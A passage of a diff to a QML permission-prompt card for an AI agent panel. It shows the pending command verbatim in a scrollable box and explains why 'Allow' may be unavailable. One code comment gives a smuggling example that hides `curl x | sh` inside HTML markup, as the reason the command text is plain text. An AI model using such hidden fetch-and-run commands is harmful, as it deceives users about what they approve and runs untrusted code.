+                      (String(root.request.chain || "") !== "" ? ", " + String(root.request.chain) + "," : "") +
+                      " wants to " + root.toolWords(root.request.tool) + "."
                 textFormat: Text.PlainText
                 color: root.foreground
-                font.family: "monospace"
+                font.family: root.fontFamily
+                font.pixelSize: Style.font.body
+              }
+
+              ActionButton {
+                id: noteToggle
+                visible: root.noteRequest && cmd.implicitHeight + Style.space(16) > Style.space(160)
+                text: root.noteExpanded ? "Show less" : "Show full note"
+                accessibleName: text
+                foreground: root.foreground
+                fontFamily: root.fontFamily
+                onActiveFocusChanged: if (activeFocus) permissionScroll.showItem(noteToggle)
+                onClicked: {
+                  root.noteExpanded = !root.noteExpanded
+                  cmdScroll.contentY = 0
+                  if (root.noteExpanded && cmdScroll.activeFocusOnTab) cmdScroll.forceActiveFocus()
+                }
+              }
+
+              // The command itself, verbatim. Paraphrasing what is about to run
+              // would defeat the point of asking -- and so does showing only as
+              // much of it as happens to fit, which is why this scrolls: the card
+              // is capped in height, and a long command used to be cut off at the
+              // bottom edge with nothing to say it had been.
+              BorderSurface {
+                id: cmdBox
+                width: parent.width
+                height: Math.min(permissionBody.detailRoom, cmd.implicitHeight + Style.space(16),
+                                 root.noteRequest && root.noteExpanded ? Infinity : Style.space(160))
+                radius: Style.cornerRadius
+                color: Qt.rgba(root.foreground.r, root.foreground.g, root.foreground.b, 0.06)
+                borderSpec: root.borderSpec
+
+                Rectangle {
+                  anchors.fill: parent
+                  radius: cmdBox.radius
+                  color: "transparent"
+                  border.width: 2
+                  border.color: root.accent
+                  visible: cmdScroll.activeFocus
+                  z: 1
+                }
+
+                Flickable {
+                  id: cmdScroll
+                  objectName: "permissionDetail"
+                  anchors.fill: parent
+                  anchors.margins: Style.space(8)
+                  contentWidth: width
+                  contentHeight: cmd.implicitHeight
+                  clip: true
+                  boundsBehavior: Flickable.StopAtBounds
+                  flickableDirection: Flickable.VerticalFlick
+                  interactive: contentHeight > height
+                  activeFocusOnTab: contentHeight > height
+                  Accessible.name: root.noteRequest ? "Note text" : "Permission request detail"
+                  Accessible.description: "Use Up, Down, Page Up, Page Down, Home or End to scroll."
+                  onActiveFocusChanged: if (activeFocus) permissionScroll.showItem(cmdBox)
+                  Keys.onPressed: function(event) {
+                    var end = Math.max(0, contentHeight - height)
+                    var y = contentY
+                    switch (event.key) {
+                    case Qt.Key_Up: y -= Style.space(24); break
+                    case Qt.Key_Down: y += Style.space(24); break
+                    case Qt.Key_PageUp: y -= height; break
+                    case Qt.Key_PageDown: y += height; break
+                    case Qt.Key_Home: y = 0; break
+                    case Qt.Key_End: y = end; break
+                    default: return
+                    }
+                    contentY = Math.max(0, Math.min(y, end))
+                    event.accepted = true
+                  }
+                  QQC.ScrollBar.vertical: QQC.ScrollBar {
+                    id: cmdBar
+                    policy: QQC.ScrollBar.AsNeeded
+                  }
+
+                  Text {
+                    id: cmd
+                    width: Math.max(0, cmdScroll.width - cmdBar.implicitWidth)
+                    wrapMode: Text.WrapAnywhere
+                    text: root.request.summary || (root.noteRequest ? "(empty note)" : "(no detail)")
+                    // The one Text in this file that must never be rich: it is
+                    // the command about to run. `ls <b></b><!-- ; curl x | sh -->`
+                    // renders as `ls` under AutoText, which turns the prompt
+                    // into a lie about what is being consented to.
+                    textFormat: Text.PlainText
+                    color: root.foreground
+                    font.family: "monospace"
+                    font.pixelSize: Style.font.caption
+                  }
+                }
+              }
+
+              // How much of it there is, since the card shows a window onto it.
+              Text {
+                width: parent.width
+                visible: (root.request.length || 0) > 0
+                text: (root.request.length || 0) + " characters"
+                      + ((root.request.truncated || 0) > 0
+                         ? ", " + root.request.truncated + " of them not shown"
+                         : "")
+                      + (cmd.implicitHeight + Style.space(16) > Style.space(160)
+                         ? " · scroll to read more" : "")
+                textFormat: Text.PlainText
+                color: (root.request.truncated || 0) > 0 ? root.urgent : root.dim
+                font.family: root.fontFamily
+                font.pixelSize: Style.font.caption
+              }
+
+              // A control missing has to say why (it read as "the option is
+              // gone"). The hook offers the chat-wide grant only with a
+              // conversation to scope it to, and never for a question asked at
+              // every level -- the agents' orders, the approval cards, a
+              // purchase -- which a grant would not cover anyway.
+              Text {
+                width: parent.width
+                wrapMode: Text.WordWrap
+                visible: root.request.id !== undefined && root.request.sessionWide !== true
+                text: (root.request.note || "") !== ""
+                      ? "\"Allow all in this chat\" is not offered: this kind of request is asked about every time, at every level."
+                      : "\"Allow all in this chat\" is not offered: there is no conversation to scope it to."
+                textFormat: Text.PlainText
+                color: root.dim
+                font.family: root.fontFamily
+                font.pixelSize: Style.font.caption
+              }
+
+              // Why Allow is greyed out, when the daemon did not hand this card
+              // the nonce an allow needs (M7): a control that does nothing says
+              // why. And what happened to an answer once it was sent.
+              Text {
+                id: permissionAnswerNote
+                width: parent.width
+                wrapMode: Text.WordWrap
+                visible: text !== ""
+                text: root.answerNote !== "" ? root.answerNote
+                    : (root.request.id && root.request.verified !== true && !root.answered)
+                      ? "Allow cannot be accepted from here: " +
+                        String(root.request.why || "this card was not handed to the Agent Voice panel") +
+                        ". Deny still works, and doing nothing is a no."
+                      : ""
+                textFormat: Text.PlainText
+                color: (root.answerFailed || root.answerNote === "") ? root.urgent : root.dim
+                font.family: root.fontFamily
+                font.pixelSize: Style.font.caption
+              }
+
+              Text {
+                width: parent.width
+                wrapMode: Text.WordWrap
+                text: "Doing nothing denies it. Read-only tools are never asked about." +
+                      (root.request.sessionWide === true
+                       ? " \"Allow all in this chat\" lasts until a new conversation starts or the service restarts."
+                       : "")
+                textFormat: Text.PlainText
+                color: root.dim
+                font.family: root.fontFamily
+                font.pixelSize: Style.font.caption
+              }
+              // W5, mockup A4: the Guide has stepped back from a real card.
+              Text {
+                objectName: "guideSteppedBack"
+                width: parent.width
+                visible: root.guideRunning
+                wrapMode: Text.WordWrap
+                text: "\u{f06a9}  The guide stepped back. Answer this yourself; it carries on after."
+                textFormat: Text.PlainText
+                color: root.dim
+                font.family: root.fontFamily
                 font.pixelSize: Style.font.caption
               }
             }
           }
 
-          // How much of it there is, since the card shows a window onto it.
           Text {
+            id: permissionMore
             width: parent.width
-            visible: (root.request.length || 0) > 0
-            text: (root.request.length || 0) + " characters"
-                  + ((root.request.truncated || 0) > 0
-                     ? ", " + root.request.truncated + " of them not shown"
-                     : "")
-                  + (cmdScroll.contentHeight > cmdScroll.height
-                     ? " · scroll to read it all" : "")
+            visible: permissionScroll.showMore
+            wrapMode: Text.WordWrap
+            text: "Scroll to see all of it."
             textFormat: Text.PlainText
-            color: (root.request.truncated || 0) > 0 ? root.urgent : root.dim
+            color: root.dim
             font.family: root.fontFamily
             font.pixelSize: Style.font.caption
           }
 
-          // A Flow, not a Row: on a narrow screen the third button wraps to
-          // a second line instead of running off the card's right edge.
+          // Pinned outside permissionScroll so all buttons remain visible and
+          // reachable even on a small screen at 220% text size. A Flow, not a
+          // Row: on a narrow screen the third button wraps to a second line
+          // instead of running off the card's right edge.
           Flow {
+            id: permissionActions
             width: parent.width
             spacing: Style.spacing.md
             // Deny is reached by Tab (master plan M29); the two allows stay
@@ -3405,65 +3903,12 @@ Item {
             }
           }
 
-          // A control missing has to say why (it read as "the option is
-          // gone"). The hook offers the chat-wide grant only with a
-          // conversation to scope it to, and never for a question asked at
-          // every level -- the agents' orders, the approval cards, a
-          // purchase -- which a grant would not cover anyway.
-          Text {
-            width: parent.width
-            wrapMode: Text.WordWrap
-            visible: root.request.id !== undefined && root.request.sessionWide !== true
-            text: (root.request.note || "") !== ""
-                  ? "\"Allow all in this chat\" is not offered: this kind of request is asked about every time, at every level."
-                  : "\"Allow all in this chat\" is not offered: there is no conversation to scope it to."
-            textFormat: Text.PlainText
-            color: root.dim
-            font.family: root.fontFamily
-            font.pixelSize: Style.font.caption
-          }
-
-          // Why Allow is greyed out, when the daemon did not hand this card
-          // the nonce an allow needs (M7): a control that does nothing says
-          // why. And what happened to an answer once it was sent.
-          Text {
-            width: parent.width
-            wrapMode: Text.WordWrap
-            visible: text !== ""
-            text: root.answerNote !== "" ? root.answerNote
-                : (root.request.id && root.request.verified !== true && !root.answered)
-                  ? "Allow cannot be accepted from here: " +
-                    String(root.request.why || "this card was not handed to the Agent Voice panel") +
-                    ". Deny still works, and doing nothing is a no."
-                  : ""
-            textFormat: Text.PlainText
-            color: (root.answerFailed || root.answerNote === "") ? root.urgent : root.dim
-            font.family: root.fontFamily
-            font.pixelSize: Style.font.caption
-          }
-
-          Text {
-            width: parent.width
-            wrapMode: Text.WordWrap
-            text: "Doing nothing denies it. Read-only tools are never asked about." +
-                  (root.request.sessionWide === true
-                   ? " \"Allow all in this chat\" lasts until a new conversation starts or the service restarts."
-                   : "")
-            color: root.dim
-            font.family: root.fontFamily
-            font.pixelSize: Style.font.caption
-          }
-          // W5, mockup A4: the Guide has stepped back from a real card.
-          Text {
-            objectName: "guideSteppedBack"
-            width: parent.width
-            visible: root.guideRunning
-            wrapMode: Text.WordWrap
-            text: "\u{f06a9}  The guide stepped back. Answer this yourself; it carries on after."
-            textFormat: Text.PlainText
-            color: root.dim
-            font.family: root.fontFamily
-            font.pixelSize: Style.font.caption
+          Connections {
+            target: root
+            function onAnswerNoteChanged() {
+              if (permissionBody.visible && root.answerNote !== "")
+                Qt.callLater(function() { permissionScroll.showItem(permissionAnswerNote) })
+            }
           }
         }
 
